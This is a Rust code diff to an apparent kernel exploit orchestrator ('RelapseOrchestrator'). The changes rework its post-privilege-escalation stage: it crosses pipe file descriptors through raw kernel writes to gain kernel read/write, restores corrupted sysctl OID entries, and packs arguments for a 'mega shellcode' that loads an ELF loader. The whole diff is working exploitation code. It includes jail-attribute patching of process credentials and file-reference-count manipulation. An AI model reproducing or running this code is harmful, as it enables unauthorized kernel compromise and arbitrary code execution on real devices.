@@ -896,7 +896,6 @@ impl RelapseOrchestrator {
             ucred + UCRED_CR_PRISON + 4,
             ucred + 0x80,
         ]);
-        let orig_ucred = ucred_reads.clone();
         let prison0 = (ucred_reads[10] as u64) | ((ucred_reads[11] as u64) << 32);
         let new_attrs = (ucred_reads[12] & 0x00FFFFFF) | (JB_ATTR << 24);
 
@@ -980,10 +979,108 @@ impl RelapseOrchestrator {
         info!("Privilege escalation complete!");
         phase!("priv_esc");
 
-        // ── Post-escalation mega shellcode ──
+        // ── Create + cross pipes (sysctl R/W) ──
+        const FDS: u64 = 0x30;
         let lk = self.stages.fw.lk;
         let sn = self.stages.fw.sn;
 
+        info!("Creating crossed pipes...");
+        let chain = self.stages.stage_pipe2_x2();
+        self.send_chain(&chain, None);
+        let pipe_data = recv_exact(&mut self.conn, 16, 45);
+        let master_rd = i32_at(&pipe_data, 0);
+        let master_wr = i32_at(&pipe_data, 4);
+        let victim_rd = i32_at(&pipe_data, 8);
+        let victim_wr = i32_at(&pipe_data, 12);
+        info!("pipes: master=[{master_rd},{master_wr}] victim=[{victim_rd},{victim_wr}]");
+
+        let fdt = self.kread64(fd_ptr);
+        let ofiles = fdt + 8;
+        info!(ofiles = format_args!("0x{ofiles:x}"));
+
+        let mfp = self.kread64(ofiles + master_rd as u64 * FDS);
+        let mfd = self.kread64(mfp);
+        let vfp = self.kread64(ofiles + victim_rd as u64 * FDS);
+        let vfd = self.kread64(vfp);
+        self.kwrite32(mfd + 0x10, (vfd & 0xFFFFFFFF) as u32);
+        self.kwrite32(mfd + 0x14, ((vfd >> 32) & 0xFFFFFFFF) as u32);
+        info!(
+            mfd = format_args!("0x{mfd:x}"),
+            vfd = format_args!("0x{vfd:x}"),
+            "Crossing"
+        );
+
+        for &fd_val in &[master_rd, master_wr, victim_rd, victim_wr] {
+            let fp = self.kread64(ofiles + fd_val as u64 * FDS);
+            let cnt = self.kread32_batch(&[fp + 0x28])[0];
+            self.kwrite32(fp + 0x28, cnt + 1);
+        }
+        info!("fhold complete");
+        phase!("pipe_crossing");
+
+        // ── Restore OIDs via pipe R/W ──
+        let pipe_fds = [master_rd, master_wr, victim_rd, victim_wr];
+        let oid_a_kind = self.stages.kbase + ro.oid_a.kind;
+        let oid_a_arg1 = self.stages.kbase + ro.oid_a.arg1;
+        let oid_b_kind = self.stages.kbase + ro.oid_b.kind;
+        let oid_b_arg1 = self.stages.kbase + ro.oid_b.arg1;
+        let oid_a_arg2 = self.stages.kbase + ro.oid_a.dead_sink;
+        let cpus_oid = oid_a_kind - 0x1C;
+        let maxcpus_oid = oid_b_kind - 0x1C;
+
+        let saved_oid_a_arg2 = self.kread32_batch(&[oid_a_arg2, oid_a_arg2 + 4]);
+
+        info!("Restoring OIDs via pipe R/W...");
+        let oid_writes: Vec<(u64, u32)> = vec![
+            (oid_c_kind_addr, ro.oid_original_kind),
+            (oid_c_arg1_addr, saved_oid_c_arg1[0]),
+            (oid_c_arg1_addr + 4, saved_oid_c_arg1[1]),
+            (maxcpus_oid + 0x58, 0),
+            (maxcpus_oid + 0x5C, 0),
+            (oid_b_kind, ro.oid_original_kind),
+            (oid_b_arg1, saved_oid_b_arg1[0]),
+            (oid_b_arg1 + 4, saved_oid_b_arg1[1]),
+            (oid_a_arg2, saved_oid_a_arg2[0]),
+            (oid_a_arg2 + 4, saved_oid_a_arg2[1]),
+            (cpus_oid + 0x58, 0),
+            (cpus_oid + 0x5C, 0),
+            (oid_a_kind, ro.oid_original_kind),
+            (oid_a_arg1, saved_oid_a_arg1[0]),
+            (oid_a_arg1 + 4, saved_oid_a_arg1[1]),
+        ];
+        let chain = self
+            .stages
+            .stage_pipe_kw32_batch(&oid_writes, pipe_fds, oid_a_kind);
+        self.send_chain(&chain, None);
+        let oid_verify = recv_exact(&mut self.conn, 8, 45);
+        if oid_verify.len() == 8 {
+            let oid_kind_after = u64_at(&oid_verify, 0);
+            let expected = ro.oid_original_kind as u64;
+            let ok = if (oid_kind_after & 0xFFFFFFFF) == expected {
+                "OK"
+            } else {
+                "MISMATCH"
+            };
+            info!(
+                after = format_args!("0x{oid_kind_after:x}"),
+                expected = format_args!("0x{expected:x}"),
+                ok,
+                "OID A kind"
+            );
+            if (oid_kind_after & 0xFFFFFFFF) != expected {
+                let chain = self.stages.stage_done("OID RESTORE VERIFY FAILED", true);
+                self.send_chain(&chain, None);
+                return Ok(false);
+            }
+        } else {
+            warn!(len = oid_verify.len(), "OID restore: no verify response");
+            let chain = self.stages.stage_done("OID RESTORE NO RESPONSE", true);
+            self.send_chain(&chain, None);
+            return Ok(false);
+        }
+        phase!("oid_restore");
+
+        // ── Load shellcode + binaries ──
         info!("Loading shellcode + binaries...");
         let post_esc_entry_off = MEGA3_ENTRY_OFFSET;
 
@@ -1037,123 +1134,62 @@ impl RelapseOrchestrator {
         );
         phase!("load_binaries");
 
-        // Resolve numeric MIBs
-        let oid_b_kind = self.stages.kbase + ro.oid_b.kind;
-        let oid_b_arg1 = self.stages.kbase + ro.oid_b.arg1;
-        let oid_a_kind = self.stages.kbase + ro.oid_a.kind;
-        let oid_a_arg1 = self.stages.kbase + ro.oid_a.arg1;
-        let cpus_oid = self.stages.kbase + ro.oid_a.kind - 0x1C;
-        let maxcpus_oid = self.stages.kbase + ro.oid_b.kind - 0x1C;
-
-        let mib_vals = self.kread32_batch(&[
-            cpus_oid + 0x18,
-            maxcpus_oid + 0x18,
-            cpus_oid + 0x08,
-            cpus_oid + 0x0C,
-        ]);
-        let cpus_num = mib_vals[0] as i32;
-        let maxcpus_num = mib_vals[1] as i32;
-        let smp_oid = (mib_vals[2] as u64) | ((mib_vals[3] as u64) << 32);
-        let smp_num = self.kread32_batch(&[smp_oid + 0x18])[0] as i32;
-
-        let mib_cpus = [1i32, smp_num, cpus_num, 0];
-        let mib_maxcpus = [1i32, smp_num, maxcpus_num, 0];
-        let mib_oidc = &ro.oid_c.mib;
-        let mib_oidc_len = mib_oidc.len() as u32;
-
+        // ── Pack mega3 args (pipe R/W layout, matching Python) ──
         let s = self.stages.scratch;
         let args_addr = s + 0x0300;
-
-        // Pack mega3 args struct (nkexp layout — no kexp, direct elfldr)
         let kernel_data_base = self.stages.kbase + self.ko.kdata_delta;
+
         let mut args: Vec<u8> = Vec::new();
-        // +0x00: fn_sysctl, fn_pipe2, fn_close, fn_aio_multi_cancel
-        args.extend_from_slice(&(self.stages.lk + lk.sysctl).to_le_bytes());
+        // +0x00: fn_read, fn_write
+        args.extend_from_slice(&(self.stages.lk + lk.read).to_le_bytes());
+        args.extend_from_slice(&(self.stages.lk + lk.write).to_le_bytes());
+        // +0x10: fn_pipe2, fn_aio_cancel
         args.extend_from_slice(&(self.stages.lk + lk.pipe2).to_le_bytes());
-        args.extend_from_slice(&(self.stages.lk + lk.close).to_le_bytes());
         args.extend_from_slice(&(self.stages.lk + lk.aio_multi_cancel.unwrap_or(0)).to_le_bytes());
-        // +0x20: mib_cpus, +0x30: mib_maxcpus, +0x40: mib_oidc
-        for &v in &mib_cpus {
-            args.extend_from_slice(&v.to_le_bytes());
-        }
-        for &v in &mib_maxcpus {
-            args.extend_from_slice(&v.to_le_bytes());
-        }
-        let mut oidc_padded_mib = mib_oidc.clone();
-        oidc_padded_mib.resize(4, 0);
-        for &v in &oidc_padded_mib {
-            args.extend_from_slice(&v.to_le_bytes());
-        }
-        // +0x50: mib_lens (3, 3, mib_oidc_len, 0)
-        args.extend_from_slice(&3u32.to_le_bytes());
-        args.extend_from_slice(&3u32.to_le_bytes());
-        args.extend_from_slice(&mib_oidc_len.to_le_bytes());
-        args.extend_from_slice(&0u32.to_le_bytes());
-        // +0x60: fd_ptr, found_proc
-        args.extend_from_slice(&fd_ptr.to_le_bytes());
-        args.extend_from_slice(&found_proc.to_le_bytes());
-        // +0x70: proc_aio_info, aio_group_waiters
-        args.extend_from_slice(&(ro.proc_aio_info as u32).to_le_bytes());
-        args.extend_from_slice(&(ro.aio_group.waiters as u32).to_le_bytes());
-        // +0x78: oid_original_kind, pad
-        args.extend_from_slice(&ro.oid_original_kind.to_le_bytes());
-        args.extend_from_slice(&0u32.to_le_bytes());
-        // +0x80: oid_c_kind_addr, oid_c_arg1_addr
-        args.extend_from_slice(&oid_c_kind_addr.to_le_bytes());
-        args.extend_from_slice(&oid_c_arg1_addr.to_le_bytes());
-        // +0x90: saved_oid_c_arg1
-        args.extend_from_slice(&saved_oid_c_arg1[0].to_le_bytes());
-        args.extend_from_slice(&saved_oid_c_arg1[1].to_le_bytes());
-        // +0x98: oid_b_kind, oid_b_arg1
-        args.extend_from_slice(&oid_b_kind.to_le_bytes());
-        args.extend_from_slice(&oid_b_arg1.to_le_bytes());
-        // +0xA8: saved_oid_b_arg1
-        args.extend_from_slice(&saved_oid_b_arg1[0].to_le_bytes());
-        args.extend_from_slice(&saved_oid_b_arg1[1].to_le_bytes());
-        // +0xB0: oid_a_kind, oid_a_arg1
-        args.extend_from_slice(&oid_a_kind.to_le_bytes());
-        args.extend_from_slice(&oid_a_arg1.to_le_bytes());
-        // +0xC0: saved_oid_a_arg1
-        args.extend_from_slice(&saved_oid_a_arg1[0].to_le_bytes());
-        args.extend_from_slice(&saved_oid_a_arg1[1].to_le_bytes());
-        // +0xC8: cleanup_ids count, valid_aio_fds count
-        args.extend_from_slice(&(cleanup_ids.len() as u32).to_le_bytes());
-        args.extend_from_slice(&(valid_aio_fds.len() as u32).to_le_bytes());
-        // +0xD0: fn_memcpy
+        // +0x20: fn_close, fn_memcpy
+        args.extend_from_slice(&(self.stages.lk + lk.close).to_le_bytes());
         args.extend_from_slice(&(self.stages.n + sn.plt_memcpy).to_le_bytes());
-        // +0xD8: elfldr_staging
-        args.extend_from_slice(&elfldr_staging.to_le_bytes());
-        // +0xE0: elfldr_size, pad
-        args.extend_from_slice(&(elfldr_bin.len() as u32).to_le_bytes());
-        args.extend_from_slice(&0u32.to_le_bytes());
-        // +0xE8: fn_jitshm_create, +0xF0: fn_mmap
-        args.extend_from_slice(&(self.stages.lk + lk.jitshm_create.unwrap_or(0)).to_le_bytes());
-        args.extend_from_slice(&(self.stages.lk + lk.mmap).to_le_bytes());
-        // +0xF8: kernel_data_base
-        args.extend_from_slice(&kernel_data_base.to_le_bytes());
-        // +0x100: fn_dlsym
-        args.extend_from_slice(&(self.stages.lk + lk.kernel_dlsym.unwrap_or(0)).to_le_bytes());
-        // +0x108: ucred address
-        args.extend_from_slice(&ucred.to_le_bytes());
-        // +0x110: original ucred values (13 × u32 + 1 × u32 pad = 56B → +0x148)
-        for &v in &orig_ucred {
-            args.extend_from_slice(&v.to_le_bytes());
-        }
-        args.extend_from_slice(&0u32.to_le_bytes());
-        // +0x148: fn_lk_socket, fn_lk_setsockopt
+        // +0x30: fn_socket, fn_setsockopt
         args.extend_from_slice(&(self.stages.lk + lk.socket).to_le_bytes());
         args.extend_from_slice(&(self.stages.lk + lk.setsockopt).to_le_bytes());
-        // +0x158: fn_pthread_create, +0x160: fn_pthread_join
+        // +0x40: fn_jitshm_create, fn_mmap
+        args.extend_from_slice(&(self.stages.lk + lk.jitshm_create.unwrap_or(0)).to_le_bytes());
+        args.extend_from_slice(&(self.stages.lk + lk.mmap).to_le_bytes());
+        // +0x50: fn_pthread_create, fn_pthread_join
         args.extend_from_slice(&(self.stages.n + sn.plt_pthread_create).to_le_bytes());
         args.extend_from_slice(&(self.stages.n + sn.plt_pthread_join).to_le_bytes());
-        // +0x168: cleanup_ids[], valid_aio_fds[], output struct
+        // +0x60: fn_dlsym, kernel_data_base
+        args.extend_from_slice(&(self.stages.lk + lk.kernel_dlsym.unwrap_or(0)).to_le_bytes());
+        args.extend_from_slice(&kernel_data_base.to_le_bytes());
+        // +0x70: pipe fds (master_rd, master_wr, victim_rd, victim_wr)
+        args.extend_from_slice(&master_rd.to_le_bytes());
+        args.extend_from_slice(&master_wr.to_le_bytes());
+        args.extend_from_slice(&victim_rd.to_le_bytes());
+        args.extend_from_slice(&victim_wr.to_le_bytes());
+        // +0x80: fd_ptr, found_proc
+        args.extend_from_slice(&fd_ptr.to_le_bytes());
+        args.extend_from_slice(&found_proc.to_le_bytes());
+        // +0x90: proc_aio_info, aio_group_waiters
+        args.extend_from_slice(&(ro.proc_aio_info as u32).to_le_bytes());
+        args.extend_from_slice(&(ro.aio_group.waiters as u32).to_le_bytes());
+        // +0x98: elfldr_staging
+        args.extend_from_slice(&elfldr_staging.to_le_bytes());
+        // +0xA0: elfldr_size, pad
+        args.extend_from_slice(&(elfldr_bin.len() as u32).to_le_bytes());
+        args.extend_from_slice(&0u32.to_le_bytes());
+        // +0xA8: fn_ioctl
+        args.extend_from_slice(&(self.stages.n + sn.plt_ioctl).to_le_bytes());
+        // +0xB0: nids, nfds
+        args.extend_from_slice(&(cleanup_ids.len() as u32).to_le_bytes());
+        args.extend_from_slice(&(valid_aio_fds.len() as u32).to_le_bytes());
+        // +0xB8: cleanup_ids[], valid_aio_fds[], output
         for &cid in &cleanup_ids {
             args.extend_from_slice(&cid.to_le_bytes());
         }
         for &fd in &valid_aio_fds {
             args.extend_from_slice(&fd.to_le_bytes());
         }
-        args.extend_from_slice(&[0u8; 0x38]);
+        args.extend_from_slice(&[0u8; 0x28]);
 
         let args_padded = pad16(args.len()) as u64;
         let chain = self.stages.stage_recv_into(args_addr, args_padded);
@@ -1170,39 +1206,42 @@ impl RelapseOrchestrator {
         let sc_stack_top = u64_at(&recv_exact(&mut self.conn, 8, 45), 0) + sc_stack;
 
         let result_abs_off =
-            0x168u64 + cleanup_ids.len() as u64 * 4 + valid_aio_fds.len() as u64 * 4;
+            0xB8u64 + cleanup_ids.len() as u64 * 4 + valid_aio_fds.len() as u64 * 4;
         phase!("send_args");
 
-        info!("Running mega shellcode (cleanup + elfldr load + launch)...");
-        std::thread::sleep(Duration::from_millis(50));
+        // ── Run mega3 (pipe R/W) ──
+        info!("Running mega shellcode (pipe R/W)...");
         let chain = self.stages.stage_call_shellcode(
             sc_base + post_esc_entry_off,
             args_addr,
             result_abs_off,
-            0x38,
+            0x28,
             sc_stack_top,
         );
         self.send_chain(&chain, None);
-        let result_data = recv_exact(&mut self.conn, 0x38, 120);
+        let result_data = recv_exact(&mut self.conn, 0x28, 120);
 
-        let master_rd = i32_at(&result_data, 0x00);
-        let master_wr = i32_at(&result_data, 0x04);
-        let victim_rd = i32_at(&result_data, 0x08);
-        let victim_wr = i32_at(&result_data, 0x0C);
-        let _sc_mfd = u64_at(&result_data, 0x10);
-        let _sc_vfd = u64_at(&result_data, 0x18);
-        let sc_zeroed = i32_at(&result_data, 0x20);
-        let sc_aio_rv = i32_at(&result_data, 0x24);
-        let sc_closed = i32_at(&result_data, 0x28);
-        let sc_elfldr_rv = i32_at(&result_data, 0x2C);
-        let sc_status = i32_at(&result_data, 0x30);
+        let sc_zeroed = i32_at(&result_data, 0x00);
+        let sc_aio_rv = i32_at(&result_data, 0x04);
+        let sc_closed = i32_at(&result_data, 0x08);
+        let sc_elfldr_rv = i32_at(&result_data, 0x0C);
+        let sc_status = i32_at(&result_data, 0x10);
+        let sc_thread_lo = i32_at(&result_data, 0x14);
+        let sc_pktinfo_rb = u64_at(&result_data, 0x18);
+        let sc_pktinfo_ex = u64_at(&result_data, 0x20);
 
-        info!("pipes: master=[{master_rd},{master_wr}] victim=[{victim_rd},{victim_wr}]");
         info!(zeroed = sc_zeroed, total = cleanup_ids.len(), "waiters");
         info!(
             aio_rv = sc_aio_rv,
             closed = sc_closed,
-            elfldr_rv = sc_elfldr_rv
+            elfldr_rv = sc_elfldr_rv,
+            status = sc_status,
+            thread = format_args!("0x{sc_thread_lo:x}"),
+        );
+        info!(
+            pktinfo_readback = format_args!("0x{sc_pktinfo_rb:x}"),
+            pktinfo_expected = format_args!("0x{sc_pktinfo_ex:x}"),
+            pktinfo_ok = (sc_pktinfo_rb == sc_pktinfo_ex),
         );
         phase!("mega_shellcode");
 
